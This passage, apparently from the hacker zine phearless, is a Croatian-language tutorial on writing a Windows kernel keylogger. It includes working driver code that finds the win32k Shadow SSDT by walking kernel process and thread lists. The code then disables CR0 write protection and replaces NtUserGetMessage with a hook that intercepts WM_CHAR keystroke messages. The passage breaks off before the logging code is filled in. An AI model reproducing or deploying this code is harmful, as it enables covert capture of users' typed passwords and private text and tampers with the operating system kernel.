@@ -1,0 +1,941 @@
+phearless — 7x06 Windows kernel, keyboard independent, keylogger
+
+7x06 Windows kernel, keyboard independent, keylogger
+eZine lover (@eZine)
+Published in 
+phearless
+ · 2 years ago
+
+                            ................... 
+                      ...::: phearless zine #7 :::... 
+
+........>---[ Windows kernel, keyboard independent, keylogger ]---<......... 
+
+.........................>---[ by C0ldCrow ]---<............................ 
+                                                      c0ldcrow.don@gmail.com 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+1. MOTIVACIJA 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+Keylogger sam po sebi, iako zanimljiv program, nije me nikada posebno zanimao. 
+Moja zelja da napisem vlastiti keylogger izvire iz potrebe da naucim nesto o 
+Windows operativnom sustavu i izradi filter drajvera. 
+Takav pristup izradi keyloggera izrazito je obecavao zahvaljujuci velikoj 
+kolicini informacija o izradi samih filter drajvera. Osim toga, lako je dostupan 
+i kod koji ide uz dokumentaciju, pa cak i jedno cjeloukupno rjesenje keyloggera 
+napisanog upravo u obliku filter drajvera za tipkovnicu.[1]-[2] 
+
+Jedina bitna promjena koju je potrebno napraviti u odnosu na orginalni kod 
+KLOG-a me motivirala da pokusam razviti drukciji keylogger. KLOG kao filter 
+drajver biljezi virtualne kodove (eng. virtual-key codes). Virtualni kodovi 
+su sami po sebi beskorisni pa KLOG ukljucuje dio koda koji odreduje koji kod 
+pripada kojem znaku ovisno o layout-u, u ovom slucaju engleski. Za hrvatski 
+layout koji koristim, konverzija bi bila drukcija, pa bi trebalo promjeniti taj 
+dio koda. To se pokazalo kao najzahtjevniji dio problema. Iz ciste ljenosti 
+problemom se nisam uopce pozabavio. Kako tih layouta ima poprilicno to znaci da 
+bi morali dodati poprilicno koda kako bi osigurali da nas keylogger savrseno 
+radi u sto je vise moguce razlicitih uvjeta. 
+
+Moguc je i drukciji pristup na jos nizoj razini, direktnim presretanjem prekida 
+s tipkovnice. Nazalost i takav pristup ne bi rjesio nas problem. Dapace, samo bi 
+ga povecao. Na tako niskoj razini od tipkovnice bi prihvatili vrijednost koja 
+predstavlja pritisnutu tipku, ali ta vrijednost ovisi o samoj tipkovnici. Takav 
+keylogger morao bi podrzavati razlicite tipkovnice kako bi znao na pravilan 
+nacin protumaciti vrijednost koju prihvati, a cak je i to daleko od pocetnog 
+cilja da vidimo koja to slova korisnik unosi preko tipkovnice. 
+
+Morati cemo se popeti po ljestvama ukoliko mislimo napraviti keylogger koji ne 
+mora pretvarati kojekakve kodove u znakove, nego samo znakove zapisivati u 
+datoteku na disku. 
+Gledajuci s pozicije aplikacije koja se izvrsava u korisnickom nacinu rada, ne 
+postoje kodovi koje je potrebno pretvoriti u znak kako bi razumjela unos 
+korisnika. Aplikacija prihvaca unos korisnika u obliku teksta. To znaci da 
+postoji kod u operativnom sustavu koji obavlja taj posao i isporucuje aplikaciji 
+znakove. Ukoliko uspijemo "zaviriti" u taj proces mozemo napraviti keylogger 
+koji ce prihvacati samo "zavrsni proizvod" - znak. 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+2. I APPRECIATE YOUR INPUT 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+Windows OS pruza aplikacijama okolinu pogonjenu dogadajima u kojoj aplikacija ne 
+mora pozvati neku funkciju OS-a kako bi prihvatila unos korisnika, nego ceka dok 
+joj OS ne dostavi unos. To se najbolje istice upravo na primjeru tipkovnice ili 
+misa. Npr. ukoliko kliknemo misem na neki gumb u prozoru koji je kreirala 
+aplikacija Windows ce upozoriti aplikaciju da je korisnik kliknio misem na 
+odredeni gumb, te aplikaciji dalje prepustiti da odluci sto ce napraviti povodom 
+tog dogadaja. 
+
+Kada korisnik pritisne tipku na tipkovnici mehanizmom prekida OS prihvaca 
+informaciju o tome koja tipka je pritisnuta. Informacija dolazi u obliku obicnog 
+broja (sve je itako broj kad su racunala u pitanju) kojega msdn literatura 
+naziva "scan code" [3]. 
+
+"Scan code" zavrsava u drajveru za tipkovnicu. Drajver razumije vrijednost, 
+odnosno razumije sto ta vrijednost predstavlja, buduci da je napisan bas za tu 
+tipkovnicu i pretvara "scan code" u virtualni kod (eng. virtual-key). MSDN 
+definira virtualni kod kao vrijednost koja je neovisna o tipkovnici, definirana 
+od strane samog OS-a i ona odreduje tipku koja je pritisnuta [3]. 
+
+Drajver tipkovnice generira poruku koja ukljucuje scan code, virtualni kod i 
+dodatne informacije o tipci koja je pritisnuta. Tu poruku smjesta na sistemski 
+red poruka (eng. system message queue). Otamo poruka odlazi na red poruka 
+odredene dretve. A pak, otamo poruke ukljanja petlja poruke dretve i salje ih 
+proceduri odgovarajuceg prozora. Sistemski red poruka je struktura podataka u 
+koju idu sve poruke prije nego dodu do odgovarajuce dretve, a svaka dretva ima 
+svoj red poruka gdje se nalaze poruke namjenjene iskljucivo njoj odnosno 
+njezinim prozorima [4]. 
+
++-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+Kojoj dretvi OS salje poruke o pritisnutim tipkama? 
+Buduci da svaka dretva ima svoj red poruka potrebno je odluciti kojoj ce biti 
+poslana poruka o pritisnutoj tipki. Poruka se salje onoj dretvi koja je vlasnik 
+prozora koji trenutno ima svojstvo "keyboard focus" (MSND termin). 
+"Keyboard focus" je privremeno svojstvo prozora koje prelazi s jednoga na drugi. 
+Onaj prozor koji ima to svojstvo dobiva poruke o pritisnutim tipkama [4]. 
++-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+
+Sada vec otprilike znamo sto trebamo napraviti. OS kreira poruku kada 
+korisnik pritisne tipku, ta poruka sadrzi informacije o tome koja tipka je bila 
+pritisnuta i ona se na kraju isporucuje aplikacijama prelaskom preko dva reda 
+poruka. Jedan red poruka je sistemski a drugi je poseban za svaku dretvu. Imamo 
+cetiri moguce lokacije na kojima mozemo presresti poruke. Prilikom ulaska i 
+izlaska bilo iz sistemskog reda poruka ili onog za dretvu. 
+Sistemski red poruka je nedokumentiran objekt unutar jezgre Windows-a, to nam 
+otezava posao buduci da smo prakticki slijepi. Situacija nije ni puno bolja s 
+druge strane. Svaka dretva ima svoj red poruka. Morali bi nadgledati svaki red 
+poruka i pri tome paziti jos na nove dretve koje tek nastaju i one koje 
+zavrsavaju. Bilo bi idealno kada bi postojala jedna funkcija koja raspodjeljuje 
+poruke svakoj dretvi, pa bi onda mogli presresti tu funkciju. 
+
++-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+Osim poruka koje generira OS postoje poruke koje generiraju i druge aplikacije 
+te se one takoder mogu izmjenjivati izmedu aplikacija. No one nam nisu od 
+interesa buduci da nisu kljucne za unos podataka iz tipkovnice. Takoder, postoji 
+i veliki broj kategorija poruka koje OS kreira. Opet, od interesa nam je samo 
+jedna kategorija. To su poruke koje pocinju s prefiksom WM - 
+"General window messages" [4]. 
+Jos jedna vazna informacija je da nema svaka dretva svoj red poruka. Samo GUI 
+dretve imaju svoj red poruka [4]. 
++-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+
+Poruke se na Windows OS-u izmjenjuju u obliku MSG strukture koja je dobro 
+dokumentirana na MSDN-u. One poruke koje nastaju kao rezultat pritiska tipki su 
+WM_KEYDOWN, WM_KEYUP, WM_SYSKEYDOWN i WM_SYSKEYUP. Te poruke zavrse na redu 
+redu poruka one dretve ciji prozor ima svojstvo "keyboard focus". No, nazalost 
+ni te poruke nam nisu zanimljive jer one sadrze samo virtualne kodove. 
+Presretanjem samo tih poruka nebi daleko dospjeli od KLOG keyloggera, zapravo 
+morali bi obavljati isti posao zbog kojega smo odlucili napraviti keylogger s 
+drukcijim pristupom. 
+
+Nama je zanimljiva poruka WM_CHAR. Ta poruka zavrsi na redu poruka dretve onda 
+kada API funkcija TranslateMessage prevede neku od upravo spomenutih WM poruka 
+(postoji i WM_SYSCHAR) [5]. API funkcija GetMessage dohvaca sljedecu poruku s 
+reda poruka dretve koja ju je pozvala. TranslateMessage i GetMessage API 
+funkcije sastavni su dio petlje unutar dretve koja radi s porukama [6]. U [6] 
+petlja je definirana ovako: 
+
+-------------------------------------------------------------------------------- 
+MSG msg; 
+BOOL bRet; 
+
+while( (bRet = GetMessage( &msg, NULL, 0, 0 )) != 0) 
+{ 
+    if (bRet == -1) 
+    { 
+        // handle the error and possibly exit 
+    } 
+    else 
+    { 
+        TranslateMessage(&msg); 
+        DispatchMessage(&msg); 
+    } 
+} 
+-------------------------------------------------------------------------------- 
+
+GetMessage dohvaca poruku s reda poruka. Pozivom API funkcije TranslateMessage 
+WM_KEY* poruke se prevode u WM_CHAR i ponovo stavljaju na red poruka dretve koja 
+poziva te API funkcije. DispatchMessage API funkcija samo poziva proceduru onog 
+prozora kome je poruka namjenjena. 
+Vazan detalj u ovom procesu je sto se dogada s WM_CHAR porukom nakon sto nastane 
+kao rezultat neke od WM_KEY* poruka. TranslateMessage API funkcija tu poruku 
+ponovo salje na red poruka dretve. To znaci, da ce u krajnjoj liniji i API 
+funkcija GetMessage dohvatiti WM_CHAR poruku. 
+
+Pod pretpostavkom da svaka GUI dretva koja se izvodi koristi API funkciju 
+GetMessage za dohvacanje poruka, mozemo napraviti keylogger koji ce zamjeniti 
+funkciju GetMessage i sam obavljati taj posao, naravno, pritom biljezeci sve 
+WM_CHAR poruke na koje naleti. 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+3. QUIDQUID LATET APPAREBIT 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+Sto stoji iza API funkcije GetMessage? Umjesto da pretrazujemo po internetu i 
+knjigama, tako specificne informacije najlakse cemo dobiti ukoliko sami isprobamo 
+na stvarnom primjeru. Pocnemo tako da napisemo jednostavan program koji poziva 
+GetMessage. Pri pogledu na njegov IAT vidimo da se referencira na user32.dll u 
+kojemu bi trebala biti definirana API funkcija GetMessage. 
+Sada vec mozemo pretpostaviti da, ukoliko iza API funkcije GetMessage stoji 
+neka kernel funkcija, ce ona biti definirana u win32k.sys kernel drajveru. 
+user32.dll sadrzi API funkcije koje sluze za izgradnju i upravljanje korisnickim 
+suceljem. win32k.sys kernel drajver je kernel kod koji podrzava user32.dll. On 
+sadrzava kernel kod za izgradnju korisnickog sucelja i opcenito interakciju s 
+korisnikom. 
+
+Nastavljamo dalje s datotekom user32.dll. Kako bi pogledali u unutrasnjost moze 
+nam posluziti IDA Pro. U popisu funkcija vidim GetMessageW. GetMessageW ocito 
+obavlja pripremne radnje za poziv funkcije _NtUserGetMessage. Ona pak ima samo 
+par linija asm koda: 
+
+-------------------------------------------------------------------------------- 
+.text:77D4918F                 mov     eax, 11A5h 
+.text:77D49194                 mov     edx, 7FFE0300h 
+.text:77D49199                 call    dword ptr [edx] 
+-------------------------------------------------------------------------------- 
+
+U eax ide vrijednost 0x11a5. Ona predstavlja indeks sistemske funkcije u SSDT 
+(index mozemo citati i kao redni broj). To je dio standardne procedure poziva 
+sistemskih funkcija na Windows OS-u. 
+Adresa u edx registru nas vodi u ntdll.dll na KiFastSystemCall funkciju koja 
+ima kljucnu instrukciju "sysenter". Nakon nje prelazimo u kernel nacin rada i 
+izvrsiti cemo funkciju koju smo odredili indeksom u registru eax (istina, nece 
+se odmah po prelasku u kernel nacin rada izvristi trazna funkcija). 
+
+Koja se to funkcija izvrsava u kernel nacinu rada? U IDA-i Pro otvaramo drugu 
+datoteku - win32k.sys. Nije problem naci funkciju NtUserGetMessage. To je 
+funkcija koja se skriva pod indeksom 0x11a5. Unutrasnji nacin funkcioniranja 
+NtUserGetMessage funkcije nam uopce nije vazan. Buduci da cemo mi napraviti 
+laznu funkciju kojoj cemo zamjeniti NtUserGetMessage (osigurati da nasa lazna 
+funkcija bude pozvana prije nje) ali cemo unutar nase lazne funkcije odmah 
+pozvati NtUserGetMessage da obavi posao koji je nuzan za pravilno funkcioniranje 
+cijelog sustava. 
+Vazni su nam samo paramteri koje prihvaca NtUserGetMessage funkcije. Vidimo da 
+ih ima isto koliko i parametara za GetMessage i uz malo istrazivanja vidimo da 
+su to isti paramteri (istog tipa - to je jedino vazno). 
+
++-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+Kako mozemo 100% biti sigurni da je NtUserGetMessage ono sto trazimo? 
+Na ovaj nacin koji sam opisao ne mozemo. Morali bi pogledati sto tocno radi 
+kod "system service dispatchera" za indeks 0x11a5. To mozemo uz pomoc WinDbg-a 
+krecuci se kroz kod nakon sysenter instrukcije u ntdll.dll-u. 
+Mogli bi takoder uz pomoc WinDbg-a pogledati koja je to adresa na indeksu 0x11a5 
+te pogledati da li kod odgovara kodu funkcije NtUserGetMessage. 
+Ali na kraju, sasvim je logicno da iza funkcije u user32.dll koja se zove 
+_NtUserGetMessage i stavlja indeks 0x11a5 u eax stoji funkcija NtUserGetMessage 
+u win32k.sys. Bilo bi krajnje smjesno kada bi se ispostavilo da indeks 0x11a5 
+odgovara funkciji NtUserSetTimer(). 
++-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+-+ 
+
+//////////////////////////////////////////////////////////////////////////////// 
+4. FOOL ME ONCE - SHAME ON YOU 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+Prije nego sto krenemo na sami proces i probleme kod hooking-a API funkcija u 
+kernel dajveru win32k.sys moram navesti par pojmova i jasno ih definirati. 
+Pojmovi se ticu nekih tablica unutar kernela koje se pak koriste kod poziva 
+sistemskih funkcija. Bez jasno definicije sta stoji iza kojega pojma vrlo se 
+lagano spetljati i krenuti u krivome smjeru. 
+Prva dva pojma su: KeServiceDescriptorTable i KeServiceDescriptorTableShadow. 
+Oni oznacavaju jednu te istu strukturu podataka u kernelu koja je definirana 
+ovako: 
+
+-------------------------------------------------------------------------------- 
+typedef struct _ServiceDescriptorEntry { 
+    ULONG *ServiceTableBase; 
+    ULONG *ServiceCounterTableBase; 
+    ULONG NumberOfServices; 
+    UCHAR *ParamTableBase; 
+} ServiceDescriptorEntry; 
+
+typedef struct _SSDT_DescriptorTables { 
+    ServiceDescriptorEntry ServiceTables[4]; 
+} SSDTDescriptorTables; 
+-------------------------------------------------------------------------------- 
+
+I KeServiceDescriptorTable i KeServiceDescriptorTableShadow su pokazivaci na 
+struct _SSDT_DescriptorTables. Oni sadrze adresu te strukture unutar kernela. 
+Adrese su razlicite sto znaci da ima dvije takve strukture [7]. 
+Nastavljamo dalje. Ta struktura ima 4 druge unutar sebe. Svaka od te 4 opisuje 
+jednu SSDT (System Service Dispatch Table). KeServiceDescriptorTable u vecini 
+slucajeva ima popunjeno samo prvi unos, i on opisuje SSDT iz ntoskrnl.exe. 
+KeServiceDescriptorTableShadow ima popunjeno prva dva unosa, prvi je opet za SSDT 
+iz ntoskrnl.exe, a drugi za SSDT iz win32k.sys. 
+
+Od sada pa na dalje u ovom tekstu. Kada kazem KeServiceDesciptorTableShadow 
+mislim na strukturu struct _SSDT_DescriptorTables (tj. pokazivac na tu strukturu), 
+a pod terminom "Shadow SSDT" mislim tocno na: 
+KeServiceDescriptorTableShadow->ServiceTables[1].ServiceTableBase 
+Znaci, samo mjesto u kernelu na kojemu su zapisane adrese API funkcija iz 
+win32k.sys kernel drajvera. 
+
+Hooking API funkcija koje se nalaze u win32k.sys znatno se razlikuje od 
+hookinga onih API funkcija koji se nalaze u ntoskrnl.exe. Imamo dva problema koja 
+prvo moramo rjesiti kako bi napravili hooking na jednaki nacin kao i u 
+ntoskrnl.exe. Prvi problem je nedostupnost adrese KeServiceDescriptorTabelShadow. 
+Bez toga nikako ne mozemo doci do Shadow SSDT-a. KeServiceDescriptorTable je 
+lagano dostupan, ali nazalost to nam ne pomaze buduci da on ne sadrzava podatke 
+o Shadow SSDT. 
+
+win32k.sys kada se prvi puta ucita u kernel registrira novu SSDT koristeci 
+funkciju KeAddSystemServiceTable(). 
+Kako system service dispatcher (KiSystemService) zna u kojoj tablici treba 
+traziti adresu funkcije? On provjerava 12 i 13 bit broja index-a i prema ta dva 
+bita odreduje u kojoj tablici treba traziti adresu. Ostalih 12 bitova koristi 
+kao index u tablici. U nasem slucaju imamo broj 0x11a5 12 i 13 bit su 01 pa 
+prema tome on ce traziti adrese u drugoj SSDT. Windows OS dopusta maksimalno 4 
+takve tablice (kao sto se vidi iz strukture struct _SSDT_DescriptorTables). 
+
+Jedan od nacina pronalazenja trazene adrese predstavljen je u tekstu Alexandera 
+Volynkina [8]. 
+Ovdje cu predstaviti drukciji nacin trazenja adresa koji sam ja koristio. 
+
+Ono sto ce nam omoguciti trazenje adrese je cinjenica da u ETHREAD strukturi 
+(koja opisuje svaku dretvu koja postoji na racunalu) postoji element koji se 
+zove ServiceTable. On je tipa pokazivac na void. U njemu je zapisana vrijednost 
+KeServiceDescriptorTable. Tu postoji bitna razlika izmedu GUI i obicne dretve. 
+GUI dretve na mjestu ServiceTable-a u strukturi ETHREAD imaju zapisane vrijednost 
+KeServiceDescriptorShadow [9]. 
+
+KTHREAD se nalazi odmah na pocetku ETHREAD bloka. Buduci da lagano mozemo 
+saznati adresu KeServiceDescriptorTable, i buduci da su ETHREAD zapravo cini 
+dvostruko vezanu listu, mozemo se kretati po toj listi, citati ServiceTable clan 
+svake dretve i usporedivati ga s vrijednoscu KeServiceDescriptorTable. Cim dodemo 
+do one razlicite vrijednosti znamo da je rijec o KeServiceDescriptorTableShadow. 
+
+Potragu za GUI dretvom mogli bi poceti i od PsGetCurrentThread() ali prvo cemo 
+naci EPROCESS strukturu nekoga GUI procesa jer ce nam trebati kasnije. Potom 
+cemo od te EPROCESS strukture krenuti prema ETHREAD u potrazi trazenom adresom. 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+5. TRAZI I NACI CES 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
+U ovom djelu teksta nalazi se kod koji trazi KeServiceDescriptorTableShadow. 
+Krecemo s funkcijom FindGUIProcess() koja trazi ETHREAD blok nekog GUI procesa. 
+Po cemu raspoznajemo GUI procese od ostalih? Za to nam sluzi jedan clan u 
+ETHREAD bloku: 
+
+kd>dt _eprocess 
+(...) 
++0x130 Win32Process     : Ptr32 Void 
+(...) 
+
+Ukoliko process nema niti jednu GUI dretvu taj pokazivac je postavljn na 
+vrijednost 0, ukoliko proces ima GUI dretvu taj pokazivac pokazuje na internu 
+strukturu win32k.sys-a, koju taj drajver odrzava za sve GUI procese. Pa, 
+prema tome, taj clan mozemo koristiti kao indikator koji ce nam pokazati da li 
+je rijec o GUI procesu. 
+
+-------------------------------------------------------------------------------- 
+ULONG FindGUIProcess(void) 
+{ 
+    ULONG CurrentEproc, Win32Process, StartEproc; 
+    PLIST_ENTRY  ProcessLink=NULL; 
+    int          Count=0; 
+
+    CurrentEproc=Win32Process=StartEproc=0; 
+    CurrentEproc=(ULONG)PsGetCurrentProcess(); 
+    StartEproc=CurrentEproc; 
+    Win32Process=*((ULONG *)(CurrentEproc+OffsetEP_Win32Process)); 
+
+    while(1) 
+    { 
+        if( Win32Process!=0 ) 
+            return CurrentEproc; 
+        if( (Count>=1)&&(CurrentEproc==StartEproc) ) 
+            return 0; 
+
+        ProcessLink=(PLIST_ENTRY)(CurrentEproc+OffsetEP_NextEPFlink); 
+        CurrentEproc=(ULONG)ProcessLink->Flink; 
+        CurrentEproc=CurrentEproc-OffsetEP_NextEPFlink; 
+        Win32Process=*((ULONG *)(CurrentEproc+OffsetEP_Win32Process)); 
+        Count++; 
+    } 
+
+    return 0; 
+} 
+-------------------------------------------------------------------------------- 
+
+Slijedi funkcija FindShadowTable() koja vraca vrijednost 
+KeServiceDescriptorTableShadow za odredeni GUI EPROCESS blok. Radi na maloprije 
+opisani nacin. S time da je tu malo upitno koje pokazivace koristit za kretanje 
+po ETHREAD bloku. Ima vise LINK_ENTRY struktura unutar ETHREAD bloka. Nisam jos 
+siguran koja cemu sluzi. Ja koristim onu na offsetu 0x22c. A, kada se prvi put 
+uputimo iz EPROCESS bloka u ETHREAD doci cemo na LIST_ENTRY na offsetu 0x1b0 pa 
+otamo onaj OffsetET_NextKTFlink na pocetku pretrazivanja. 
+
+-------------------------------------------------------------------------------- 
+ULONG FindShadowTable(ULONG GUIEprocess) 
+{ 
+    ULONG CurrentEthread, CurrentTable, StartEthread, ServiceTable; 
+    PLIST_ENTRY ThreadLink=NULL; 
+    int Count=0; 
+
+    CurrentEthread=CurrentTable=StartEthread=ServiceTable=0; 
+    ServiceTable=(ULONG)*(&(KeServiceDescriptorTable.ServiceTableBase)); 
+    CurrentEthread=*((ULONG *)(GUIEprocess+OffsetEP_NextETFlink)); 
+    CurrentEthread=CurrentEthread-OffsetET_NextKTFlink; 
+    StartEthread=CurrentEthread; 
+    CurrentTable=*((ULONG *)(CurrentEthread+OffsetET_ServiceTable)); 
+
+    while(1) 
+    { 
+        if( CurrentTable!=ServiceTable ) 
+            return CurrentTable; 
+
+        if( (Count>=1)&&(CurrentEthread==StartEthread) ) 
+            return 0; 
+
+        ThreadLink=(PLIST_ENTRY)(CurrentEthread+OffsetET_NextETFlink); 
+        CurrentEthread=(ULONG)ThreadLink->Flink; 
+        CurrentEthread=CurrentEthread-OffsetET_NextETFlink; 
+        CurrentTable=*((ULONG *)(CurrentEthread+OffsetET_ServiceTable)); 
+        Count++; 
+    } 
+
+    return 0; 
+} 
+-------------------------------------------------------------------------------- 
+
+Slijede deklaracije i DriverEntry() funkcija koja poziva ove dvije funkcije: 
+
+-------------------------------------------------------------------------------- 
+#define OffsetEP_Win32Process  0x130 /* EPROCESS.Win32Process */ 
+#define OffsetEP_NextEPFlink   0x88  /* EPROCESS.ActiveProcessLink.Flink */ 
+#define OffsetEP_NextETFlink   0x50  /* EPROCESS.KPROCESS.ThreadListEntry.Flink */ 
+#define OffsetET_NextKTFlink   0x1b0 /* ETHREAD.KTHREAD.ThreadListEntry.Flink */ 
+#define OffsetET_NextETFlink   0x22c /* ETHREAD.ThreadListEntry.Flink */ 
+#define OffsetET_ServiceTable  0xe0  /* ETHREAD.KTHREAD.ServiceTable */ 
+
+#pragma pack(1) 
+typedef struct _ServiceDescriptorEntry { 
+    ULONG *ServiceTableBase; 
+    ULONG *ServiceCounterTableBase; 
+    ULONG NumberOfServices; 
+    UCHAR *ParamTableBase; 
+} ServiceDescriptorEntry; 
+#pragma pack() 
+
+typedef struct _SSDT_DescriptorTables { 
+    ServiceDescriptorEntry ServiceTables[4]; 
+} SSDTDescriptorTables; 
+
+extern ServiceDescriptorEntry KeServiceDescriptorTable; 
+
+NTSTATUS DriverEntry (IN PDRIVER_OBJECT DriverObject, IN PUNICODE_STRING RegistryPath) 
+{ 
+    ULONG GUIEprocess, *GetMessageAddr; 
+    SSDTDescriptorTables *ShadowTable=NULL; 
+
+    GUIEprocess=0; 
+
+    KeEnterCriticalRegion(); 
+    GUIEprocess=FindGUIProcess(); 
+    KeLeaveCriticalRegion(); 
+
+    KeEnterCriticalRegion(); 
+    ShadowTable=(SSDTDescriptorTables *)FindShadowTable(GUIEprocess); 
+    KeLeaveCriticalRegion(); 
+-------------------------------------------------------------------------------- 
+
+Koristimo kriticne odsjecke kako bi se osigurali. Naime i 
+ETHREAD i EPROCESS gradevni su elemeti dvostruko vezane liste koje predstavljaju 
+dinamicne strukture podataka u kernelu, buduci da nove deretve i procesi mogu 
+nastati ili prekinuti s radom u bilo kojem trenutku i time su njihovi EPROCESS i 
+ETHREAD blokovi obrisani ili uneseni u listu. 
+Kako mi ne koristimo nikakvo definirano sucelje za pretrazivanje tih lista moramo 
+paziti da se one ne promjene dok ih pretrazujemo. 
+
+Mana ovog pristupa jesu offseti koje nam koriste za kretanje po ETHREAD i EPROCESS 
+blokovima. Oni su specificni za svaku verziju OS-a i SP-a. 
+
+Sada dolazimo i do toga zasto nam je potrebna adresa EPROCESS bloka nekoga GUI 
+procesa. Razlog je da izbjegnemo PAGE_FAULT_IN_NONPAGED_AREA BSOD. 
+Problem je u MmPageEntireDriver() koji od win32k.sys napravi pageble drajver. 
+Ponasa se gotovo kao user mode process. To znaci da ukoliko uvjeti nisu pravi 
+necemo uopce moci doci do Shadow Table-a jer jednostavno ta virtualna adresa nece 
+biti mapirana. 
+Pod povoljnom okolinom mislim na to da moramo biti u kontekstu onog procesa u 
+kojemu ta virtualna adresa ima smisla. Jer o virtualnim adresama mozemo samo 
+govoriti u kontekstu procesa buduci da oni odreduju adresi prostor. A proces u 
+kojemu ta adresa ima smisla je GUI proces jer on koristi funkcije iz 
+win32k.sys-a. 
+Prema tome da bi pisali po tim memorijskim adresama moramo promjeniti aktivni 
+kontekst u neki GUI proces. Zato smo prvo trazili GUI EPROCESS. Promjenu 
+konteksta mozemo napraviti pomocu funkcije KeAttachProcess(). 
+
+Nasao sam prijedlog da bi se to takoder moglo ostvariti tako da napisemo svoj 
+gui program koji ce pomocu IOCTL-a poslati drajveru neki komandu i kada se kod 
+u drajveru bude izvrsavao on ce onda biti u kontekstu GUI procesa. No mislim da 
+je ovakav nacin jednostavniji [10]. 
+
+Sada nam slijedi da napravimo sam hooking funkcije NtUserGetMessage. Ovaj kratak 
+kod bi trebao obaviti taj posao: 
+
+-------------------------------------------------------------------------------- 
+#define INDEX_GETMESSAGE       0x1a5 
+typedef NTSTATUS (*NTUSERGETMESSAGE)(OUT ULONG pMsg, 
+                                     IN ULONG hWnd, 
+                                     IN ULONG FilterMin, 
+                                     IN ULONG FilterMax); 
+NTUSERGETMESSAGE OldGetMessage; 
+
+GetMessageAddr=ShadowTable->ServiceTables[1].ServiceTableBase+INDEX_GETMESSAGE; 
+
+KeAttachProcess((PEPROCESS)GUIEprocess); 
+
+OldGetMessage=(NTUSERGETMESSAGE)(*GetMessageAddr); 
+
+_asm 
+{ 
+    cli 
+	mov eax, cr0 
+	and eax, not 10000H 
+    mov cr0, eax 
+} 
+*GetMessageAddr=NewGetMessage; 
+_asm 
+{ 
+    mov eax, cr0 
+    or eax, 10000H 
+	mov cr0, eax 
+	sti 
+} 
+
+KeDetachProcess(); 
+-------------------------------------------------------------------------------- 
+
+Vec sam prije spomenio zasto je index NtUserGetMessage() 0x1a5. Znaci da je 
+njezina adresa 0x1a5 po redu u tablici. 
+U ShadowTable->ServiceTables[1].ServiceTableBase je zapisana adresa pocetka 
+tablice. Buduci da je ServiceTableBase pokazivac na ULONG kada na njega dodamo 
+INDEX_GETMESSAGE zbog lijepe stvari koja se zove aritmetika pokazivaca kompajler 
+ce automatski to uvecati u koracima od 4 bajta (velicina ULONG-a) i time odmah 
+dolazimo do adrese na kojoj je zapisana adresa NtUserGetMessage() funkcije. 
+ServiceTableBase moze biti i pokazivac na char ali bi onda morali zbrojiti s 
+INDEX_GETMESSAGE*sizeof(ULONG). Inace ce kompajler zbrajati u koracima od jedan 
+bajt. Ovakve sitnice je vazno shvatiti, uprotivnome mogli bi zaraditi dodatno 
+vrijeme uz WinDbg. 
+
+Nakon sto promjenimo kontekst u GUI proces, prvo sto moramo napraviti je 
+spremiti adresu NtUserGetMessage() funkcije. OldGetMessage je pokazivac na tu 
+funkciju i pomocu njega cemo kasnije pozvati orginalnu funkciju u nasoj "laznoj" 
+funkciji. Druga linija u gornjem kodu definira tip pokazivac na funkciju 
+NtUserGetMessage(). To nam opet treba za kompajler kako bi on znao kako 
+pravilno pozvati funkciju. Treba paziti da broj argumenata bude jednak i da im 
+velicina bude jednaka inace nece pravilno pozvati funkciju i nastaju problemi. 
+
+Asm dio koda sluzi da onesposobimo prekide, uklonimo zastitu jer SSDT je 
+zasticen od pisanja. Potom zamjenimo adresu prave funkcije s nasom laznom. 
+Ovakav nacin skidanja zastite i osiguravanje atomiranosti operacije kroz 
+onesposobljavanje prekida nije bas prikladan svugdje. Na MP racunalima trebali 
+bi koristiti neki robusniji mehanizam zastite i kernel funkcije za atomirane 
+operacije. 
+
+Unutar nase lazne funkcije nista posebno 
+
+-------------------------------------------------------------------------------- 
+typedef struct _POINT { 
+    ULONG x; 
+    ULONG y; 
+} POINT; 
+
+typedef struct _MSG { 
+    ULONG hWnd; 
+    ULONG message; 
+    ULONG wParam; 
+    ULONG lParam; 
+    ULONG time; 
+    POINT pt; 
+} MSG, *PMSG; 
+
+NTSTATUS NTAPI NewGetMessage(OUT ULONG pMsg, IN ULONG hWnd, IN ULONG FilterMin, IN ULONG FilterMax) 
+{ 
+    NTSTATUS APIStatus; 
+    PMSG MsgStruct; 
+
+    APIStatus=OldGetMessage(pMsg, hWnd, FilterMin, FilterMax); 
+
+    MsgStruct=(PMSG)pMsg; 
+    if( MsgStruct->message==WM_CHAR ) 
+    { 
+        /* Message we're looking for */ 
+    } 
+
+    return APIStatus; 
+} 
+-------------------------------------------------------------------------------- 
+
+Prvo pozovemo orginalnu funkciju koja ce obaviti onaj pravi posao. Izvrsavanje 
+se potom vrati u nasu funkciju. Provjerimo da li je funkcija dohvatila WM_CHAR 
+poruku, ako je samo trebamo zabiljeziti to. 
+
+ 
+//////////////////////////////////////////////////////////////////////////////// 
+6. JA TE VOLIM JOS, PRICI NIJE KRAJ 
+\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\\ 
+
